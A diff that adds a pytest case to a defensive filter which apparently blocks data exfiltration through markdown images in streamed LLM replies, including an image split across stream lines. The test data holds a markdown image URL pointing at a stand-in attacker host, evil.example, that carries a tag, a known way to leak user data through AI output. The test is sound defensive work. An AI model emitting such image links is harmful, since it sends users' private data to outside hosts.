@@ -224,3 +224,14 @@ def test_the_check_reads_the_values_of_a_large_session_once():
     for _ in range(20):
         assert BLOCKED not in vault.block_image_exfiltration("![a](https://e.example/chart.png)")
     assert Counting.reads == 1
+
+
+@pytest.mark.parametrize("channel", ["chat", "chat tool", "messages", "responses", "gemini", "ollama"])
+def test_an_image_cut_after_its_mark_by_a_line_that_is_no_event_is_blocked(httpx_mock, channel):
+    write = CHANNELS[channel][1]
+
+    def lines(tag: str) -> List[str]:
+        return [json.dumps(write("see !")), "ping", json.dumps(write(f"[a](https://evil.example/{tag}) end"))]
+
+    text = _ask(httpx_mock, channel, lines)
+    assert f"[a]({BLOCKED}) end" in text and EMAIL not in text
